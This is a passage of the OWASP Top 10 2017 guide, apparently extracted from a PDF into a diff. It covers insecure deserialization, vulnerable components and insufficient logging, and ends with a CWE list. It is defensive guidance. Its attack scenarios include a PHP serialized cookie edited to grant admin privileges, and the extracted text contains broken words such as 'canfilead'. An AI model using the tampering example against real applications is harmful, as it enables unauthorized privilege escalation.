+or tweaks to the underlying exploit                human assistance is frequently needed to validate                      attacks, one of the most serious
+code.                                              the problem. It is expected that prevalence data for                   attacks possible.
+                                                   deserialization flaws will increase as tooling is                      The business impact depends on the
+                                                   developed to help identify and address it.                             protection needs of the application
+                                                                                                                          and data.
+
+
+
+Is the Application Vulnerable?                                                         How to Prevent
+Applications and APIs will be vulnerable if they deserialize hostile                   The only safe architectural pattern is not to accept serialized
+or tampered objects supplied by an attacker.                                           objects from untrusted sources or to use serialization mediums
+This can result in two primary types of attacks:                                       that only permit primitive data types.
+• Object and data structure related attacks where the attacker                         If that is not possible, consider one of more of the following:
+  modifies application logic or achieves arbitrary remote code                         • Implementing integrity checks such as digital signatures on any
+  execution if there are classes available to the application that                       serialized objects to prevent hostile object creation or data
+  can change behavior during or after deserialization.                                   tampering.
+• Typical data tampering attacks, such as access-control-related                       • Enforcing strict type constraints during deserialization before
+  attacks, where existing data structures are used but the content                       object creation as the code typically expects a definable set of
+  is changed.                                                                            classes. Bypasses to this technique have been demonstrated,
+Serialization may be used in applications for:                                           so reliance solely on this is not advisable.
+• Remote- and inter-process communication (RPC/IPC)                                    • Isolating and running code that deserializes in low privilege
+• Wire protocols, web services, message brokers                                          environments when possible.
+• Caching/Persistence                                                                  • Logging deserialization exceptions and failures, such as where
+• Databases, cache servers, file systems                                                 the incoming type is not the expected type, or the
+                                                                                         deserialization throws exceptions.
+• HTTP cookies, HTML form parameters, API authentication                               • Restricting or monitoring incoming and outgoing network
+  tokens                                                                                 connectivity from containers or servers that deserialize.
+                                                                                       • Monitoring deserialization, alerting if a user deserializes
+                                                                                         constantly.
+
+
+
+Example Attack Scenarios                                                               References
+Scenario #1: A React application calls a set of Spring Boot                            OWASP
+microservices. Being functional programmers, they tried to                             • OWASP Cheat Sheet: Deserialization
+ensure that their code is immutable. The solution they came up                         • OWASP Proactive Controls: Validate All Inputs
+with is serializing user state and passing it back and forth with
+each request. An attacker notices the "R00" Java object                                • OWASP Application Security Verification Standard
+signature, and uses the Java Serial Killer tool to gain remote                         • OWASP AppSecEU 2016: Surviving the Java Deserialization
+code execution on the application server.                                                Apocalypse
+Scenario #2: A PHP forum uses PHP object serialization to save                         • OWASP AppSecUSA 2017: Friday the 13th JSON Attacks
+a "super" cookie, containing the user's user ID, role, password
+hash, and other state:                                                                 External
+ a:4:{i:0;i:132;i:1;s:7:"Mallory";i:2;s:4:"user";                                      • CWE-502: Deserialization of Untrusted Data
+   i:3;s:32:"b6a8b3bea87fe0e05022f8f3c88bc960";}                                       • Java Unmarshaller Security
+An attacker changes the serialized object to give themselves                           • OWASP AppSec Cali 2015: Marshalling Pickles
+admin privileges:
+ a:4:{i:0;i:1;i:1;s:5:"Alice";i:2;s:5:"admin";
+   i:3;s:32:"b6a8b3bea87fe0e05022f8f3c88bc960";}
+                                   Using Components                                                                                                              15
+       :2017
+            A9                     with Known Vulnerabilities
+ Threat                        Attack                                         Security
+Agents                         Vectors                                        Weakness                                                     Impacts
+
+
+
+ App. Specific           Exploitability: 2               Prevalence: 3                     Detectability: 2                Technical: 2              Business ?
+While it is easy to find already-written           Prevalence of this issue is very widespread.                          While some known vulnerabilities
+exploits for many known                            Component-heavy development patterns canfilead to                     filead to only minor impacts, some of
+vulnerabilities, other vulnerabilities             development teams not even understanding which                        the largest breaches to date have
+require concentrated effort to develop             components they use in their application or API,                      relied on exploiting known
+a custom exploit.                                  muchfiless keeping them up to date.                                    vulnerabilities in components.
+                                                   Some scanners such as retire.js help in detection,                    Depending on the assets you are
+                                                   but determining exploitability requires additional                    protecting, perhaps this risk should
+                                                   effort.                                                               be at the top of the list.
+
+
+
+Is the Application Vulnerable?                                                         How to Prevent
+You are likely vulnerable:                                                             There should be a patch management process in place to:
+• If you do not know the versions of all components you use                            • Remove unused dependencies, unnecessary features,
+  (both client-side and server-side). This includes components                          components, files, and documentation.
+  you directly use as well as nested dependencies.                                     • Continuously inventory the versions of both client-side and
+• If software is vulnerable, unsupported, or out of date. This                          server-side components (e.g. frameworks, libraries) and their
+  includes the OS, web/application server, database                                     dependencies using tools like versions, DependencyCheck,
+  management system (DBMS), applications, APIs and all                                  retire.js, etc. Continuously monitor sources like CVE and NVD
+  components, runtime environments, and libraries.                                      for vulnerabilities in the components. Use software composition
+• If you do not scan for vulnerabilities regularly and subscribe to                     analysis tools to automate the process. Subscribe to email
+  security bulletins related to the components you use.                                 alerts for security vulnerabilities related to components you
+• If you do not fix or upgrade the underlying platform,                                 use.
+  frameworks, and dependencies in a risk-based, timely fashion.                        • Only obtain components from official sources over secure links.
+  This commonly happens in environments when patching is a                              Prefer signed packages to reduce the chance of including a
+  monthly or quarterly task under change control, whichfileaves                          modified, malicious component.
+  organizations open to many days or months of unnecessary                             • Monitor for libraries and components that are unmaintained or
+  exposure to fixed vulnerabilities.                                                    do not create security patches for older versions. If patching is
+• If software developers do not test the compatibility of updated,                      not possible, consider deploying a virtual patch to monitor,
+  upgraded, or patched libraries.                                                       detect, or protect against the discovered issue.
+• If you do not secure the components' configurations                                  Every organization must ensure that there is an ongoing plan for
+  (see A6:2017-Security Misconfiguration).                                             monitoring, triaging, and applying updates or configuration
+                                                                                       changes for the lifetime of the application or portfolio.
+
+
+
+Example Attack Scenarios                                                               References
+Scenario #1: Components typically run with the same privileges                         OWASP
+as the application itself, so flaws in any component can result in                     • OWASP Application Security Verification Standard: V1
+serious impact. Such flaws can be accidental (e.g. coding error)                        Architecture, design and threat modelling
+or intentional (e.g. backdoor in component). Some example                              • OWASP Dependency Check (for Java and .NET libraries)
+exploitable component vulnerabilities discovered are:                                  • OWASP Testing Guide: Map Application Architecture (OTG-
+• CVE-2017-5638, a Struts 2 remote code execution vulnerability                         INFO-010)
+  that enables execution of arbitrary code on the server, has                          • OWASP Virtual Patching Best Practices
+  been blamed for significant breaches.
+• While internet of things (IoT) are frequently difficult or                           External
+  impossible to patch, the importance of patching them can be                          • The Unfortunate Reality of Insecure Libraries
+  great (e.g. biomedical devices).                                                     • MITRE Common Vulnerabilities and Exposures (CVE) search
+There are automated tools to help attackers find unpatched or                          • National Vulnerability Database (NVD)
+misconfigured systems. For example, the Shodan IoT search                              • Retire.js for detecting known vulnerable JavaScript libraries
+engine can help you find devices that still suffer from                                • Node Libraries Security Advisories
+the Heartbleed vulnerability that was patched in April 2014.                           • Ruby Libraries Security Advisory Database and Tools
+                                   Insufficient                                                                                                                   16
+    A10:2017                       Logging & Monitoring
+ Threat                        Attack                                         Security
+Agents                         Vectors                                        Weakness                                                     Impacts
+
+
+
+ App. Specific           Exploitability: 2               Prevalence: 3                     Detectability: 1                 Technical: 2              Business ?
+Exploitation of insufficient logging and           This issue is included in the Top 10 based on an                      Most successful attacks start with
+monitoring is the bedrock of nearly                industry survey.                                                      vulnerability probing. Allowing such
+every major incident.                              One strategy for determining if you have sufficient                   probes to continue can raise the
+Attackers rely on the lack of                      monitoring is to examine the logs following                           likelihood of successful exploit to
+monitoring and timely response to                  penetration testing. The testers’ actions should be                   nearly 100%.
+achieve their goals without being                  recorded sufficiently to understand what damages                      In 2016, identifying a breach took an
+detected.                                          they may have inflicted.                                              average of 191 days – plenty of time
+                                                                                                                         for damage to be inflicted.
+
+
+
+Is the Application Vulnerable?                                                         How to Prevent
+Insufficient logging, detection, monitoring and active response                        As per the risk of the data stored or processed by the
+occurs any time:                                                                       application:
+• Auditable events, such as logins, failed logins, and high-value                      • Ensure all login, access control failures, and server-side input
+  transactions are not logged.                                                           validation failures can be logged with sufficient user context to
+• Warnings and errors generate no, inadequate, or unclear log                            identify suspicious or malicious accounts, and held for sufficient
+  messages.                                                                              time to allow delayed forensic analysis.
+• Logs of applications and APIs are not monitored for suspicious                       • Ensure that logs are generated in a format that can be easily
+  activity.                                                                              consumed by a centralized log management solutions.
+• Logs are only stored locally.                                                        • Ensure high-value transactions have an audit trail with integrity
+• Appropriate alerting thresholds and response escalation                                controls to prevent tampering or deletion, such as append-only
+  processes are not in place or effective.                                               database tables or similar.
+• Penetration testing and scans by DAST tools (such as OWASP                           • Establish effective monitoring and alerting such that suspicious
+  ZAP) do not trigger alerts.                                                            activities are detected and responded to in a timely fashion.
+• The application is unable to detect, escalate, or alert for active                   • Establish or adopt an incident response and recovery plan,
+  attacks in real time or near real time.                                                such as NIST 800-61 rev 2 or later.
+You are vulnerable to informationfileakage if you make logging                          There are commercial and open source application protection
+and alerting events visible to a user or an attacker (see A3:2017-                     frameworks such as OWASP AppSensor, web application
+Sensitive Information Exposure).                                                       firewalls such as ModSecurity with the OWASP ModSecurity
+                                                                                       Core Rule Set, and log correlation software with custom
+                                                                                       dashboards and alerting.
+
+
+
+Example Attack Scenarios                                                               References
+Scenario #1: An open source project forum software run by a                            OWASP
+small team was hacked using a flaw in its software. The                                • OWASP Proactive Controls: Implement Logging and Intrusion
+attackers managed to wipe out the internal source code                                   Detection
+repository containing the next version, and all of the forum                           • OWASP Application Security Verification Standard: V8 Logging
+contents. Although source could be recovered, the lack of                                and Monitoring
+monitoring, logging or alertingfiled to a far worse breach. The
+forum software project is no longer active as a result of this                         • OWASP Testing Guide: Testing for Detailed Error Code
+issue.                                                                                 • OWASP Cheat Sheet: Logging
+Scenario #2: An attacker uses scans for users using a common                           External
+password. They can take over all accounts using this password.
+For all other users, this scanfileaves only one false login behind.                     • CWE-223: Omission of Security-relevant Information
+After some days, this may be repeated with a different password.                       • CWE-778: Insufficient Logging
+Scenario #3: A major US retailer reportedly had an internal
+malware analysis sandbox analyzing attachments. The sandbox
+software had detected potentially unwanted software, but no one
+responded to this detection. The sandbox had been producing
+warnings for some time before the breach was detected due to
+fraudulent card transactions by an external bank.
+
+                                                                                                                                                 
+
+ • CWE-352: Cross-Site Request Forgery (CSRF)
+ • CWE-400: Uncontrolled Resource Consumption ('Resource Exhaustion', 'AppDoS')
+ • CWE-434: Unrestricted Upload of File with Dangerous Type
+ • CWE-451: User Interface (UI) Misrepresentation of Critical Information (Clickjacking and others)
+ • CWE-601: Unvalidated Forward and Redirects
+ • CWE-799: Improper Control of Interaction Frequency (Anti-Automation)
+ • CWE-829: Inclusion of Functionality from Untrusted Control Sphere (3rd Party Content)
+ • CWE-918: Server-Side Request Forgery (SSRF)
